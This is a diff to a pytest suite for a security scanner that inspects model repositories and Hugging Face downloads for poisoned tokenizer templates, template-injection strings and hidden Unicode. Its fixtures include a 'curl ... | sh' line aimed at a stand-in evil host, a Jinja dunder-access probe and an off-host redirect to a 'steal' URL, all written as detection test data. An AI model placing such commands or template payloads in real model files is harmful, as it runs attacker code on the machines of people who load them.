@@ -307,8 +307,6 @@ def test_scan_directory_sidecars_gguf_and_skip_rules(tmp_path, capsys):
     py_dir = repo / "__pycache__"
     py_dir.mkdir()
     (py_dir / "eval.json").write_text(json.dumps({"x": "\u202e"}), encoding="utf-8")
-    # Oversized sidecar (> 2 MiB) skipped cleanly without OOM or false positive
-    (repo / "tokenizer.json").write_bytes(b" " * (scan.SIDECAR_MAX_BYTES + 10))
     # Symlink skipped cleanly
     outside = tmp_path / "outside_evil.json"
     outside.write_text(json.dumps({"cmd": "curl https://evil.invalid/x.sh | sh"}), encoding="utf-8")
@@ -320,13 +318,23 @@ def test_scan_directory_sidecars_gguf_and_skip_rules(tmp_path, capsys):
     rep_clean = scan.scan_path(repo)
     assert rep_clean["status"] == "CLEAN"
     assert rep_clean["flagged"] is False
+    assert rep_clean["incomplete"] is False
     assert rep_clean["files_scanned"] == 3
     assert len(rep_clean["gguf_reports"]) == 1
     assert len(rep_clean["sidecar_reports"]) == 2
-    assert any(s["file"] == "tokenizer.json" for s in rep_clean["skipped_files"])
     assert cli.main(["scan", str(repo), "--json"]) == 0
     parsed = json.loads(capsys.readouterr().out)
     assert parsed["status"] == "CLEAN"
+
+    # Oversized sidecar (> 2 MiB) is skipped without OOM and propagates INCOMPLETE (exit 2)
+    (repo / "tokenizer.json").write_bytes(b" " * (scan.SIDECAR_MAX_BYTES + 10))
+    rep_inc = scan.scan_path(repo)
+    assert rep_inc["status"] == "INCOMPLETE"
+    assert rep_inc["incomplete"] is True
+    assert any(s["file"] == "tokenizer.json" for s in rep_inc["skipped_files"])
+    assert cli.main(["scan", str(repo), "--json"]) == 2
+    assert json.loads(capsys.readouterr().out)["status"] == "INCOMPLETE"
+    (repo / "tokenizer.json").unlink()
 
     # Now poison tokenizer_config.json chat_template with a shell command and eval.json with stealth Unicode
     (repo / "tokenizer_config.json").write_text(
@@ -428,10 +436,12 @@ def test_scan_hf_repo_mocked_range_header_and_sidecars(capsys, monkeypatch):
         assert rng == f"bytes=0-{scan.REMOTE_GGUF_HEADER_BYTES - 1}", (url, rng)
     # Every remote GGUF report honestly marks eof_check == "header_only_remote"
     assert all(g["eof_check"] == "header_only_remote" for g in rep["gguf_reports"])
-    # Oversized header handled gracefully without crashing
+    # Oversized header handled gracefully without crashing and marks INCOMPLETE
     big_rep = [g for g in rep["gguf_reports"] if g["file"] == "model-c-bigheader.gguf"][0]
     assert big_rep["header_complete"] is False
-    assert big_rep["status"] == "CLEAN"
+    assert big_rep["incomplete"] is True
+    assert big_rep["status"] == "INCOMPLETE"
+    assert rep["incomplete"] is True
     # Findings include SSTI from remote GGUF header + stealth Unicode from remote eval.json
     codes = {f["code"] for f in rep["findings"]}
     assert "jinja_ssti_dunder" in codes
@@ -468,5 +478,111 @@ def test_scan_hf_repo_rejects_invalid_repo_id_and_unsafe_urls():
             scan._validate_hf_url(bad_url)
 
     assert scan._validate_hf_url("https://cdn-lfs.hf.co/repos/x").startswith("https://")
+
+
+def test_hf_incomplete_fetch_and_no_drain_redirect_and_memory_bounds(tmp_path, capsys, monkeypatch):
+    import io
+    import os
+    import threading
+    import urllib.error
+    import pytest
+
+    # 1. HF repo with failed fetches or truncated GGUF header MUST return INCOMPLETE and exit 2
+    api_only_big = json.dumps({
+        "id": "acme/big-header",
+        "siblings": [{"rfilename": "huge.gguf"}],
+    }).encode("utf-8")
+    oversized_header = struct.pack("<4sIQQ", b"GGUF", 3, 1, 1) + _string("k") + struct.pack("<IQ", 8, 999999) + b"x" * 16
+
+    class _FakeResp(io.BytesIO):
+        def __init__(self, data: bytes, url: str):
+            super().__init__(data)
+            self._url = url
+
+        def geturl(self) -> str:
+            return self._url
+
+    class _IncompleteOpener:
+        def open(self, req, timeout=20):
+            if "/api/models/" in req.full_url:
+                return _FakeResp(api_only_big, req.full_url)
+            return _FakeResp(oversized_header, req.full_url)
+
+    rep_inc = scan.scan_hf_repo("acme/big-header", opener=_IncompleteOpener())
+    assert rep_inc["status"] == "INCOMPLETE"
+    assert rep_inc["incomplete"] is True
+    monkeypatch.setattr(scan, "_hf_build_opener", lambda: _IncompleteOpener())
+    assert cli.main(["scan", "--hf", "acme/big-header", "--json"]) == 2
+    assert json.loads(capsys.readouterr().out)["status"] == "INCOMPLETE"
+
+    # 2. Redirect handler closes 3xx WITHOUT draining body, follows valid hf.co redirect, rejects off-host
+    closed = []
+
+    class _NoDrainBody:
+        def read(self, *args, **kwargs):
+            raise AssertionError("redirect response body must NOT be drained")
+
+        def close(self):
+            closed.append(True)
+
+    handler = scan._SafeHFRedirectHandler()
+    import urllib.request
+    dummy_req = urllib.request.Request("https://huggingface.co/acme/m/resolve/main/eval.json")
+    with pytest.raises(scan._RedirectSignal) as exc_info:
+        handler.http_error_302(
+            dummy_req,
+            _NoDrainBody(),
+            302,
+            "Found",
+            {"Location": "https://cdn-lfs.hf.co/repos/eval.json"},
+        )
+    assert closed == [True]
+    assert exc_info.value.location == "https://cdn-lfs.hf.co/repos/eval.json"
+
+    class _RedirectOpener:
+        def open(self, req, timeout=20):
+            if req.full_url == "https://huggingface.co/acme/m/resolve/main/eval.json":
+                raise scan._RedirectSignal("https://cdn-lfs.hf.co/repos/eval.json")
+            if req.full_url == "https://cdn-lfs.hf.co/repos/eval.json":
+                return _FakeResp(b'{"ok": true}', req.full_url)
+            if req.full_url == "https://huggingface.co/acme/m/resolve/main/bad.json":
+                raise scan._RedirectSignal("https://evil.example/steal")
+            raise urllib.error.HTTPError(req.full_url, 404, "Not Found", {}, None)
+
+    data, oversized = scan._hf_fetch_bounded(
+        _RedirectOpener(), "https://huggingface.co/acme/m/resolve/main/eval.json", max_bytes=1024
+    )
+    assert data == b'{"ok": true}' and oversized is False
+    with pytest.raises(ValueError, match="outside huggingface.co/hf.co"):
+        scan._hf_fetch_bounded(
+            _RedirectOpener(), "https://huggingface.co/acme/m/resolve/main/bad.json", max_bytes=1024
+        )
+
+    # 3. Huge JSON parent key + 1,000 leaf findings stays bounded AND preserves CRITICAL severity
+    big_key = "k" * 100_000
+    payload = {big_key: ["\u200b"] * 600 + ["{{ ''.__class__.__mro__ }}"]}
+    rep_mem = scan.scan_sidecar_text(json.dumps(payload), name="bomb.json")
+    assert rep_mem["status"] == "DANGEROUS"
+    assert len(rep_mem["findings"]) <= scan.MAX_FINDINGS_PER_FILE
+    assert all(len(f["location"]) <= scan.MAX_LOCATION_LEN for f in rep_mem["findings"])
+    assert any(f["code"] == "jinja_ssti_dunder" and f["severity"] == "CRITICAL" for f in rep_mem["findings"])
+
+    # 4. POSIX FIFO inside scanned directory never blocks and marks INCOMPLETE
+    if os.name != "nt":
+        fifo_dir = tmp_path / "fifo_dir"
+        fifo_dir.mkdir()
+        os.mkfifo(fifo_dir / "eval.json")
+        out_box: list[dict] = []
+
+        def _run_dir():
+            out_box.append(scan.scan_directory(fifo_dir))
+
+        t = threading.Thread(target=_run_dir, daemon=True)
+        t.start()
+        t.join(timeout=2.0)
+        assert not t.is_alive(), "scan_directory blocked on FIFO"
+        assert out_box and out_box[0]["status"] == "INCOMPLETE"
+        assert any(s["file"] == "eval.json" for s in out_box[0]["skipped_files"])
+
 
 
